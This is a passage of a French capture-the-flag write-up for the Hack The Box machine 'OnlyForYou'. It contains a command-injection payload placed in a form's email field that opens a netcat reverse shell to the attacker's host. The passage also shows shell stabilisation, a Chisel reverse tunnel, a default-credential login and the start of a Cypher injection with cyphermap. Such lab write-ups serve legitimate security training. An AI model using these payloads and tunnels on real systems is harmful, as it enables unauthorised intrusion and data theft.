+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">curl</span> <span class="l">-i</span> <span class="l">-s</span> <span class="l">-k</span> <span class="l">-X</span> $<span class="s1">&#39;POST&#39;</span> <span class="l">-H</span> $<span class="s1">&#39;Host: only4you.htb&#39;</span> <span class="l">--data-binary</span> $<span class="s1">&#39;name=x6r3g&amp;email=x6r3g%40example.com|rm+/tmp/f%3bmkfifo+/tmp/f%3bcat+/tmp/f|bash+-i+2&gt;%261|nc+10.10.16.69+4444+&gt;/tmp/f&amp;subject=test&amp;message=test&#39;</span> $<span class="s1">&#39;http://only4you.htb/&#39;</span>
+</span></span></code></pre></div><p>ça mouline quelques instants et le shell arrive</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">nc</span> <span class="l">-lnvp</span> 4444
+</span></span><span class="line"><span class="cl"><span class="nf">Ncat:</span> Version 7.80 <span class="o">(</span> <span class="nf">https://nmap.org/ncat</span> <span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="nf">Ncat:</span> Listening on :::4444
+</span></span><span class="line"><span class="cl"><span class="nf">Ncat:</span> Listening on 0.0.0.0:4444
+</span></span><span class="line"><span class="cl"><span class="nf">Ncat:</span> Connection from 10.10.11.210.
+</span></span><span class="line"><span class="cl"><span class="nf">Ncat:</span> Connection from 10.10.11.210:42426.
+</span></span><span class="line"><span class="cl"><span class="nf">bash:</span> cannot set terminal process group <span class="o">(</span><span class="nf">1014</span><span class="o">)</span>: Inappropriate ioctl for device
+</span></span><span class="line"><span class="cl"><span class="nf">bash:</span> no job control in this shell
+</span></span><span class="line"><span class="cl"><span class="nf">bash-5.0</span>$ id
+</span></span><span class="line"><span class="cl"><span class="nf">id</span>
+</span></span><span class="line"><span class="cl"><span class="nv">uid</span>=33<span class="o">(</span><span class="nf">www-data</span><span class="o">)</span> gid=33<span class="o">(</span><span class="nf">www-data</span><span class="o">)</span> groups=33<span class="o">(</span><span class="nf">www-data</span><span class="o">)</span>
+</span></span></code></pre></div><p>galère upgrade shell dans exegol, à creuser.
+c&rsquo;est la variable TERM en fait qui pose soucis, comme ça ça marche bien</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="nf">[www-data@only4you:~/only4you.htb]</span>$ script /dev/null <span class="l">-c</span> /bin/bash
+</span></span><span class="line"><span class="cl"><span class="c1"># OU</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[www-data@only4you:~/only4you.htb]</span>$ python3 <span class="l">-c</span> <span class="s1">&#39;import pty; pty.spawn(&#34;/bin/bash&#34;)&#39;</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[x6r3g@e14</span> ~]$ <span class="o">&lt;</span>CTRL + Z<span class="o">&gt;</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[x6r3g@e14</span> ~]$ stty raw <span class="l">-echo</span><span class="o">;</span> <span class="nf">fg</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[1]</span>  + 4806 continued  nc <span class="l">-lnvp</span> 4444
+</span></span><span class="line"><span class="cl">                                    <span class="nf">export</span> TERM=xterm-256color <span class="nv">&lt;enter&gt;</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[www-data@only4you:~/only4you.htb]</span>$ pw <span class="nv">&lt;tab&gt;</span>
+</span></span><span class="line"><span class="cl"><span class="nf">pwck</span>      pwconv    pwd       pwdx      pwunconv
+</span></span></code></pre></div><h2 id="pivoting">Pivoting<a class="pil" href="#pivoting" aria-label="Lien vers cette section">§</a></h2><p>Avec un shell stable, reprise de la reconnaissance</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="nf">[www-data@only4you:~/only4you.htb]</span>$ netstat <span class="l">-ntaupe</span>
+</span></span><span class="line"><span class="cl"><span class="nf">netstat</span> <span class="l">-ntaupe</span>
+</span></span><span class="line"><span class="cl"><span class="nf">Active</span> Internet connections <span class="o">(</span><span class="nf">servers</span> and established<span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="nf">Proto</span> Recv-Q Send-Q Local Address           Foreign Address         State       User       Inode      PID/Program name
+</span></span><span class="line"><span class="cl"><span class="nf">tcp</span>        0      0 127.0.0.53:53           0.0.0.0:*               LISTEN      101        35221      -
+</span></span><span class="line"><span class="cl"><span class="nf">tcp</span>        0      0 0.0.0.0:22              0.0.0.0:*               LISTEN      0          37971      -
+</span></span><span class="line"><span class="cl"><span class="nf">tcp</span>        0      0 127.0.0.1:3000          0.0.0.0:*               LISTEN      1001       39339      -
+</span></span><span class="line"><span class="cl"><span class="nf">tcp</span>        0      0 127.0.0.1:8001          0.0.0.0:*               LISTEN      1001       39123      -
+</span></span><span class="line"><span class="cl"><span class="nf">tcp</span>        0      0 127.0.0.1:33060         0.0.0.0:*               LISTEN      113        38292      -
+</span></span><span class="line"><span class="cl"><span class="nf">tcp</span>        0      0 127.0.0.1:3306          0.0.0.0:*               LISTEN      113        39235      -
+</span></span><span class="line"><span class="cl"><span class="nf">tcp</span>        0      0 0.0.0.0:80              0.0.0.0:*               LISTEN      0          38937      1045/nginx: worker
+</span></span><span class="line"><span class="cl"><span class="nf">tcp</span>        0     16 10.10.11.210:48468      10.10.16.69:4444        ESTABLISHED 33         225364     12881/nc
+</span></span><span class="line"><span class="cl"><span class="nf">tcp</span>        0      1 10.10.11.210:54098      8.8.8.8:53              SYN_SENT    101        225542     -
+</span></span><span class="line"><span class="cl"><span class="nf">tcp</span>        0      0 10.10.11.210:45860      10.10.16.69:4444        CLOSE_WAIT  33         223097     12700/nc
+</span></span><span class="line"><span class="cl"><span class="nf">tcp6</span>       0      0 127.0.0.1:7474          :::*                    LISTEN      997        39870      -
+</span></span><span class="line"><span class="cl"><span class="nf">tcp6</span>       0      0 :::22                   :::*                    LISTEN      0          37979      -
+</span></span><span class="line"><span class="cl"><span class="nf">tcp6</span>       0      0 127.0.0.1:7687          :::*                    LISTEN      997        39861      -
+</span></span><span class="line"><span class="cl"><span class="nf">udp</span>        0      0 127.0.0.53:53           0.0.0.0:*                           101        35220      -
+</span></span><span class="line"><span class="cl"><span class="nf">udp</span>        0      0 0.0.0.0:68              0.0.0.0:*                           0          34950      -
+</span></span><span class="line"><span class="cl"><span class="nf">udp</span>        0      0 127.0.0.1:36568         127.0.0.53:53           ESTABLISHED 102        225541     -
+</span></span></code></pre></div><h3 id="tunnel-inverse-avec-chisel">Tunnel inverse avec Chisel<a class="pil" href="#tunnel-inverse-avec-chisel" aria-label="Lien vers cette section">§</a></h3><p>Selon les ports en écoute et l&rsquo;analyse des fichiers de logs on a bien quelques autres services ui tournent.</p>
+<pre tabindex="0"><code class="language-log" data-lang="log">2023-04-18 07:45:46.616+0000 WARN  [o.n.k.i.c.VmPauseMonitorComponent] Detected VM stop-the-world pause: {pauseTime=410, gcTime=0, gcCount=0}
+2023-04-18 07:45:47.050+0000 INFO  [o.n.s.CommunityNeoWebServer] Remote interface available at http://localhost:7474/
+2023-04-18 07:45:47.050+0000 INFO  [o.n.s.A.ServerComponentsLifecycleAdapter] Web server started.</code></pre><p>Pour pouvoir y accéder il est nécessaire de créer un tunnel avec chisel pour tout les ports en écoute soit <code>3000,3306,7474,7687,8001,33060</code></p>
+<p>chisel serveur depuis ma machine</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">chisel</span> server <span class="l">-p</span> 8000 <span class="l">--reverse</span> <span class="o">&amp;</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[1]</span> 9134
+</span></span><span class="line"><span class="cl"><span class="nf">2023/08/13</span> 10:46:48 server: Reverse tunnelling enabled
+</span></span><span class="line"><span class="cl"><span class="nf">2023/08/13</span> 10:46:48 server: Fingerprint i8yuEqqbnx8Ptpb+ezHInR9QVVrrWAhboMJsxMRfUhg=
+</span></span><span class="line"><span class="cl"><span class="nf">2023/08/13</span> 10:47:16 server: session#1: tun: proxy#R:3000=<span class="o">&gt;3000</span>: Listening
+</span></span><span class="line"><span class="cl"><span class="nf">2023/08/13</span> 10:47:16 server: session#1: tun: proxy#R:3306=<span class="o">&gt;3306</span>: Listening
+</span></span><span class="line"><span class="cl"><span class="nf">2023/08/13</span> 10:47:16 server: session#1: tun: proxy#R:7474=<span class="o">&gt;7474</span>: Listening
+</span></span><span class="line"><span class="cl"><span class="nf">2023/08/13</span> 10:47:16 server: session#1: tun: proxy#R:7687=<span class="o">&gt;7687</span>: Listening
+</span></span><span class="line"><span class="cl"><span class="nf">2023/08/13</span> 10:47:16 server: session#1: tun: proxy#R:8001=<span class="o">&gt;8001</span>: Listening
+</span></span><span class="line"><span class="cl"><span class="nf">2023/08/13</span> 10:47:16 server: session#1: tun: proxy#R:33060=<span class="o">&gt;33060</span>: Listening
+</span></span><span class="line"><span class="cl"><span class="nf">2023/08/13</span> 10:48:13 server: session#3: tun: proxy#R:13306=<span class="o">&gt;3306</span>: Listening
+</span></span></code></pre></div><p>chisel client depuis le revshell</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="nf">[www-data@only4you:~/only4you.htb]</span>$ /tmp/chisel client \
+</span></span><span class="line"><span class="cl">10.10.16.69:8000 \
+</span></span><span class="line"><span class="cl">R:3000:127.0.0.1:3000 \
+</span></span><span class="line"><span class="cl">R:3306:127.0.0.1:3306 \
+</span></span><span class="line"><span class="cl">R:7474:127.0.0.1:7474 \
+</span></span><span class="line"><span class="cl">R:7687:127.0.0.1:7687 \
+</span></span><span class="line"><span class="cl">R:8001:127.0.0.1:8001 \
+</span></span><span class="line"><span class="cl">R:33060:127.0.0.1:33060 <span class="o">&amp;</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[1]</span> 8111
+</span></span></code></pre></div><p>chisel résultat, mapping des ports</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">netstat</span> <span class="l">-ntaupe</span>
+</span></span><span class="line"><span class="cl"><span class="nf">Active</span> Internet connections <span class="o">(</span><span class="nf">servers</span> and established<span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="nf">Proto</span> Recv-Q Send-Q Local Address           Foreign Address         State       User       Inode      PID/Program name
+</span></span><span class="line"><span class="cl"><span class="nf">tcp</span>        0      0 127.0.0.1:55988         127.0.0.1:3000          TIME_WAIT   0          0          -
+</span></span><span class="line"><span class="cl"><span class="nf">tcp</span>        0      0 127.0.0.1:49978         127.0.0.1:3000          TIME_WAIT   0          0          -
+</span></span><span class="line"><span class="cl"><span class="nf">tcp</span>        0      0 10.10.16.69:4445        10.10.11.210:45730      ESTABLISHED 0          158765     8090/nc
+</span></span><span class="line"><span class="cl"><span class="nf">tcp</span>        0      0 127.0.0.1:54946         127.0.0.1:3000          TIME_WAIT   0          0          -
+</span></span><span class="line"><span class="cl"><span class="nf">tcp</span>        0      0 127.0.0.1:46866         127.0.0.1:3000          ESTABLISHED 0          159077     9160/nmap
+</span></span><span class="line"><span class="cl"><span class="nf">tcp</span>        0      0 127.0.0.1:41770         127.0.0.1:33060         TIME_WAIT   0          0          -
+</span></span><span class="line"><span class="cl"><span class="nf">tcp</span>        0      0 127.0.0.1:41974         127.0.0.1:3306          TIME_WAIT   0          0          -
+</span></span><span class="line"><span class="cl"><span class="nf">tcp</span>        0      0 127.0.0.1:54956         127.0.0.1:3000          TIME_WAIT   0          0          -
+</span></span><span class="line"><span class="cl"><span class="nf">tcp</span>        0      0 127.0.0.1:46864         127.0.0.1:3000          TIME_WAIT   0          0          -
+</span></span><span class="line"><span class="cl"><span class="nf">tcp</span>        0      0 127.0.0.1:45594         127.0.0.1:7474          TIME_WAIT   0          0          -
+</span></span><span class="line"><span class="cl"><span class="nf">tcp</span>        0      0 127.0.0.1:54918         127.0.0.1:3000          TIME_WAIT   0          0          -
+</span></span><span class="line"><span class="cl"><span class="nf">tcp</span>        0      0 127.0.0.1:38894         127.0.0.1:3000          TIME_WAIT   0          0          -
+</span></span><span class="line"><span class="cl"><span class="nf">tcp</span>        0      0 10.10.16.69:4444        10.10.11.210:43772      ESTABLISHED 0          152026     8031/nc
+</span></span><span class="line"><span class="cl"><span class="nf">tcp</span>        0      0 127.0.0.1:55978         127.0.0.1:3000          TIME_WAIT   0          0          -
+</span></span><span class="line"><span class="cl"><span class="nf">tcp</span>        0      0 127.0.0.1:52312         127.0.0.1:7687          TIME_WAIT   0          0          -
+</span></span><span class="line"><span class="cl"><span class="nf">tcp</span>        0      0 127.0.0.1:49970         127.0.0.1:3000          TIME_WAIT   0          0          -
+</span></span><span class="line"><span class="cl"><span class="nf">tcp</span>        0      0 127.0.0.1:38910         127.0.0.1:3000          TIME_WAIT   0          0          -
+</span></span></code></pre></div><h3 id="scans-sur-le-localhost">Scans sur le localhost<a class="pil" href="#scans-sur-le-localhost" aria-label="Lien vers cette section">§</a></h3><p>Donc sur les différents ports on aurait :</p>
+<ul>
+<li><code>3000</code> : Du <a href="https://gogs.io/" target="_blank" rel="noopener">Gogs</a> pour du Git, &ldquo;<em>A painless self-hosted Git service.</em>&rdquo;</li>
+<li><code>3306</code> : du mysql</li>
+<li><code>7474</code> : du neo4j</li>
+<li><code>7687</code>: du neo4j (bolt)</li>
+<li><code>8001</code> : du web, avec un <code>/login</code></li>
+<li><code>33060</code> : je sais pas, du mysql aussi&hellip;</li>
+</ul>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">nmap</span> <span class="l">-sCV</span> <span class="l">-p</span> 3000,3306,7474,7687,8001,33060 127.0.0.1
+</span></span><span class="line"><span class="cl"><span class="nf">...</span>
+</span></span><span class="line"><span class="cl"><span class="nf">PORT</span>      STATE SERVICE VERSION
+</span></span><span class="line"><span class="cl"><span class="nf">3000/tcp</span>  open  ppp?
+</span></span><span class="line"><span class="cl"><span class="o">|</span> <span class="nf">fingerprint-strings:</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span>   <span class="nf">GenericLines,</span> Help, RTSPRequest:
+</span></span><span class="line"><span class="cl"><span class="o">|</span>     <span class="nf">...</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span>   <span class="nf">GetRequest:</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span>     <span class="nf">HTTP/1.0</span> 200 OK
+</span></span><span class="line"><span class="cl"><span class="o">|</span>     <span class="nf">...</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span>     <span class="nf">Set-Cookie:</span> i_like_gogs=e97012115bd28406<span class="o">;</span> <span class="nv">Path</span>=/<span class="o">;</span> <span class="nf">HttpOnly</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span>     <span class="nf">...</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span>     <span class="o">&lt;</span>meta <span class="nv">name</span>=<span class="s2">&#34;author&#34;</span> <span class="nv">content</span>=<span class="s2">&#34;Gogs&#34;</span> <span class="nf">/</span><span class="o">&gt;</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span>     <span class="o">&lt;</span>meta <span class="nv">name</span>=<span class="s2">&#34;description&#34;</span> <span class="nv">content</span>=<span class="s2">&#34;Gogs is a painless self-hosted Git service&#34;</span> <span class="nf">/</span><span class="o">&gt;</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span>     <span class="o">&lt;</span>meta <span class="nv">name</span>=<span class="s2">&#34;keywords&#34;</span> <span class="nv">content</span>=<span class="s2">&#34;go, git, self-hosted, gogs&#34;</span><span class="o">&gt;</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span>    <span class="nf">...</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span><span class="nf">_</span>    template: base/footer:15:47: executing <span class="s2">&#34;base/footer&#34;</span> at <span class="o">&lt;</span>.PageStartTime<span class="o">&gt;</span>: invalid value<span class="o">;</span> <span class="nf">expected</span> time.Time
+</span></span><span class="line"><span class="cl"><span class="nf">3306/tcp</span>  open  mysql   MySQL 8.0.32-0ubuntu0.20.04.2
+</span></span><span class="line"><span class="cl"><span class="o">|</span> <span class="nf">mysql-info:</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span>   <span class="nf">Protocol:</span> 10
+</span></span><span class="line"><span class="cl"><span class="o">|</span>   <span class="nf">Version:</span> 8.0.32-0ubuntu0.20.04.2
+</span></span><span class="line"><span class="cl"><span class="o">|</span>   <span class="nf">...</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span> <span class="nf">ssl-cert:</span> Subject: commonName=MySQL_Server_8.0.31_Auto_Generated_Server_Certificate
+</span></span><span class="line"><span class="cl"><span class="o">|</span> <span class="nf">Not</span> valid before: 2022-11-30T20:23:26
+</span></span><span class="line"><span class="cl"><span class="o">|</span><span class="nf">_Not</span> valid after:  2032-11-27T20:23:26
+</span></span><span class="line"><span class="cl"><span class="nf">7474/tcp</span>  open  neo4j?
+</span></span><span class="line"><span class="cl"><span class="o">|</span> <span class="nf">fingerprint-strings:</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span>   <span class="nf">...</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span>     <span class="s2">&#34;bolt_routing&#34;</span> : <span class="s2">&#34;neo4j://127.0.0.1:7687&#34;</span>,
+</span></span><span class="line"><span class="cl"><span class="o">|</span>     <span class="s2">&#34;transaction&#34;</span> : <span class="s2">&#34;http://127.0.0.1:7474/db/{databaseName}/tx&#34;</span>,
+</span></span><span class="line"><span class="cl"><span class="o">|</span>     <span class="s2">&#34;bolt_direct&#34;</span> : <span class="s2">&#34;bolt://127.0.0.1:7687&#34;</span>,
+</span></span><span class="line"><span class="cl"><span class="o">|</span>     <span class="s2">&#34;neo4j_version&#34;</span> : <span class="s2">&#34;5.6.0&#34;</span>,
+</span></span><span class="line"><span class="cl"><span class="o">|</span>     <span class="s2">&#34;neo4j_edition&#34;</span> : <span class="s2">&#34;community&#34;</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span>   <span class="nf">...</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span><span class="nf">_</span>    <span class="nv">&lt;h1&gt;</span>Bad Message 505<span class="o">&lt;</span>/h1<span class="o">&gt;</span><span class="nv">&lt;pre&gt;</span>reason: Unknown Version<span class="o">&lt;</span>/pre<span class="o">&gt;</span>
+</span></span><span class="line"><span class="cl"><span class="nf">7687/tcp</span>  open  bolt?
+</span></span><span class="line"><span class="cl"><span class="nf">8001/tcp</span>  open  http    Gunicorn 20.0.4
+</span></span><span class="line"><span class="cl"><span class="o">|</span><span class="nf">_http-server-header:</span> gunicorn/20.0.4
+</span></span><span class="line"><span class="cl"><span class="o">|</span> <span class="nf">http-title:</span> Login
+</span></span><span class="line"><span class="cl"><span class="o">|</span><span class="nf">_Requested</span> resource was /login
+</span></span><span class="line"><span class="cl"><span class="nf">33060/tcp</span> open  mysqlx?
+</span></span><span class="line"><span class="cl"><span class="o">|</span> <span class="nf">fingerprint-strings:</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span>   <span class="nf">DNSStatusRequestTCP,</span> LDAPSearchReq, NotesRPC, SSLSessionReq, TLSSessionReq, X11Probe, afp:
+</span></span><span class="line"><span class="cl"><span class="o">|</span>     <span class="nf">Invalid</span> message<span class="s2">&#34;</span>
+</span></span><span class="line"><span class="cl"><span class="s2">|     ...</span>
+</span></span><span class="line"><span class="cl"><span class="s2">|_    HY000</span>
+</span></span></code></pre></div><h3 id="neo4j-sur-1270017474">Neo4j sur 127.0.0.1:7474<a class="pil" href="#neo4j-sur-1270017474" aria-label="Lien vers cette section">§</a></h3><p>test identifiants par défaut
+neo4j / neo4j =&gt; NOK</p>
+<figure class="photo" id="fig-12">
+<a class="zoom-in" href="#zoom-12" aria-label="Agrandir l’image"><img src="/img/HTB-OnlyForYou-11_hu_473fa18ee9c8c69.webp" alt="" width="1046" height="615" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-12" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-12"><span>[fermer]</span></a>
+<img src="/img/HTB-OnlyForYou-11.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-OnlyForYou-11.png">Ouvrir le fichier original</a>
+</div><p>il s&rsquo;agit de la version <code>5.4.0</code> du 11/01/2023 donc pas trop récente non plus mais je ne trouve rien de probant dans les CVE ou les releases suivantes.</p>
+<figure class="photo" id="fig-13">
+<a class="zoom-in" href="#zoom-13" aria-label="Agrandir l’image"><img src="/img/HTB-OnlyForYou-12_hu_834cca21b3fa558.webp" alt="" width="963" height="651" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-13" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-13"><span>[fermer]</span></a>
+<img src="/img/HTB-OnlyForYou-12.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-OnlyForYou-12.png">Ouvrir le fichier original</a>
+</div><h3 id="appli-web-sur-1270018001">Appli web sur 127.0.0.1:8001<a class="pil" href="#appli-web-sur-1270018001" aria-label="Lien vers cette section">§</a></h3><p>tests identifiants de base.
+admin / admin =&gt; ok</p>
+<figure class="photo" id="fig-14">
+<a class="zoom-in" href="#zoom-14" aria-label="Agrandir l’image"><img src="/img/HTB-OnlyForYou-9_hu_8682d7fd129e620b.webp" alt="" width="1039" height="661" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-14" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-14"><span>[fermer]</span></a>
+<img src="/img/HTB-OnlyForYou-9.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-OnlyForYou-9.png">Ouvrir le fichier original</a>
+</div><p>Dans les tasks on voit que la base neo4j à été migrée, dans les logs debug je cherche une info version mais rien</p>
+<figure class="photo" id="fig-15">
+<a class="zoom-in" href="#zoom-15" aria-label="Agrandir l’image"><img src="/img/HTB-OnlyForYou-10_hu_26c6ece096db2523.webp" alt="" width="1039" height="991" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-15" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-15"><span>[fermer]</span></a>
+<img src="/img/HTB-OnlyForYou-10.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-OnlyForYou-10.png">Ouvrir le fichier original</a>
+</div><p>cette appli utilise neo4j comme db, test requêtes</p>
+<figure class="photo" id="fig-16">
+<a class="zoom-in" href="#zoom-16" aria-label="Agrandir l’image"><img src="/img/HTB-OnlyForYou-13_hu_44ad56c1ba883efc.webp" alt="" width="920" height="374" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-16" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-16"><span>[fermer]</span></a>
+<img src="/img/HTB-OnlyForYou-13.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-OnlyForYou-13.png">Ouvrir le fichier original</a>
+</div><p>la requête sous-jacente</p>
+<figure class="photo" id="fig-17">
+<a class="zoom-in" href="#zoom-17" aria-label="Agrandir l’image"><img src="/img/HTB-OnlyForYou-14_hu_b246aebceaba8345.webp" alt="" width="882" height="621" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-17" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-17"><span>[fermer]</span></a>
+<img src="/img/HTB-OnlyForYou-14.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-OnlyForYou-14.png">Ouvrir le fichier original</a>
+</div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">curl</span> <span class="l">-i</span> <span class="l">-s</span> <span class="l">-k</span> <span class="l">-X</span> $<span class="s1">&#39;POST&#39;</span> <span class="l">-H</span> $<span class="s1">&#39;Host: 127.0.0.1:8001&#39;</span> <span class="l">-b</span> $<span class="s1">&#39;session=94b45d3d-be69-440b-a79d-c66865df1d87&#39;</span> <span class="l">--data-binary</span> $<span class="s1">&#39;search=Sa&#39;</span> $<span class="s1">&#39;http://127.0.0.1:8001/search&#39;</span>
+</span></span></code></pre></div><h2 id="sqli">SQLi<a class="pil" href="#sqli" aria-label="Lien vers cette section">§</a></h2><p>Une recherche google &ldquo;sqlmap neo4j&rdquo;, le premier résultat amène sur un tool <a href="https://github.com/sectroyer/cyphermap" target="_blank" rel="noopener">cyphermap</a> et sur la partie <a href="https://book.hacktricks.xyz/pentesting-web/sql-injection/cypher-injection-neo4j" target="_blank" rel="noopener">cypher-injection-neo4j</a> de la base de connaissance HackTricks.</p>
+<figure class="photo" id="fig-18">
+<a class="zoom-in" href="#zoom-18" aria-label="Agrandir l’image"><img src="/img/HTB-OnlyForYou-16_hu_27060df92f9b5116.webp" alt="" width="961" height="478" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-18" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-18"><span>[fermer]</span></a>
+<img src="/img/HTB-OnlyForYou-16.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-OnlyForYou-16.png">Ouvrir le fichier original</a>
+</div><h4 id="cyphermap">Cyphermap<a class="pil" href="#cyphermap" aria-label="Lien vers cette section">§</a></h4><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">python3</span> cyphermap.py <span class="l">-h</span>
+</span></span><span class="line"><span class="cl"><span class="nf">Cypher</span> Mapping Tool by sectroyer v0.4
+</span></span><span class="line"><span class="cl"><span class="nf">usage:</span> cyphermap.py [-h] <span class="l">-u</span> URL [-d DATA] [-c COOKIE] [-s STRING] [-t TIMEOUT] [-D DOMAIN] [-L] [-P PROPERTIES] [-K KEYS]
+</span></span><span class="line"><span class="cl"><span class="nf">Tool</span> for mapping cypher databases <span class="o">(</span><span class="k">for</span> <span class="nv">example</span> <span class="nv">neo4j</span><span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="nf">optional</span> arguments:
+</span></span><span class="line"><span class="cl">  <span class="l">-h,</span> <span class="l">--help</span>            <span class="nf">show</span> this help message and exit
+</span></span><span class="line"><span class="cl">  <span class="l">-u</span> URL, <span class="l">--url</span> <span class="nf">URL</span>     Target URL
+</span></span><span class="line"><span class="cl">  <span class="l">-d</span> <span class="nf">DATA,</span> <span class="l">--data</span> DATA  POST data
+</span></span><span class="line"><span class="cl">  <span class="l">-c</span> <span class="nf">COOKIE,</span> <span class="l">--cookie</span> COOKIE
+</span></span><span class="line"><span class="cl">                        <span class="nf">Request</span> cookie
+</span></span><span class="line"><span class="cl">  <span class="l">-s</span> <span class="nf">STRING,</span> <span class="l">--string</span> STRING
+</span></span><span class="line"><span class="cl">                        <span class="nf">Blind</span> string
+</span></span><span class="line"><span class="cl">  <span class="l">-t</span> TIMEOUT, <span class="l">--timeout</span> <span class="nf">TIMEOUT</span>
+</span></span><span class="line"><span class="cl">                        <span class="nf">Connection</span> timeout
+</span></span><span class="line"><span class="cl">  <span class="l">-D</span> DOMAIN, <span class="l">--domain</span> <span class="nf">DOMAIN</span>
+</span></span><span class="line"><span class="cl">                        <span class="nf">timeout</span> domain to use. Default: .test.com
+</span></span><span class="line"><span class="cl">  <span class="l">-L,</span> <span class="l">--labels</span>          <span class="nf">Dump</span> labels
+</span></span><span class="line"><span class="cl">  <span class="l">-P</span> <span class="nf">PROPERTIES,</span> <span class="l">--properties</span> PROPERTIES
+</span></span><span class="line"><span class="cl">                        <span class="nf">Dump</span> properties for label
+</span></span><span class="line"><span class="cl">  <span class="l">-K</span> <span class="nf">KEYS,</span> <span class="l">--keys</span> KEYS  Dump keys for property
+</span></span></code></pre></div><p>requête via burp, pour récupérer la <code>session</code>  active puis, récupération des &ldquo;labels&rdquo;, ça marche bien on a en retour les labels <code>user</code> et <code>employee</code></p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">python3</span> cyphermap.py <span class="l">-u</span> <span class="s2">&#34;http://127.0.0.1:8001/search&#34;</span> <span class="l">-d</span> <span class="s2">&#34;search=Sa*&#34;</span> <span class="l">-c</span> <span class="s2">&#34;session=540057a5-b367-4a0c-997e-cc29acd7561f;&#34;</span>  <span class="l">-s</span> Sarah <span class="l">-L</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">Cypher</span> Mapping Tool by sectroyer v0.4
+</span></span><span class="line"><span class="cl"><span class="nf">Injection</span> type: <span class="s1">&#39;</span>
+</span></span><span class="line"><span class="cl"><span class="s1">Dumping labels....</span>
+</span></span><span class="line"><span class="cl"><span class="s1">Number of labels found: 2</span>
+</span></span><span class="line"><span class="cl"><span class="s1">Size of label number 1/2: 4</span>
+</span></span><span class="line"><span class="cl"><span class="s1">Value of label number 1/2: user</span>
+</span></span><span class="line"><span class="cl"><span class="s1">Size of label number 2/2: 8</span>
+</span></span><span class="line"><span class="cl"><span class="s1">Value of label number 2/2: employee</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="s1">Labels:</span>
+</span></span><span class="line"><span class="cl"><span class="s1">+----------+</span>
+</span></span><span class="line"><span class="cl"><span class="s1">| user     |</span>
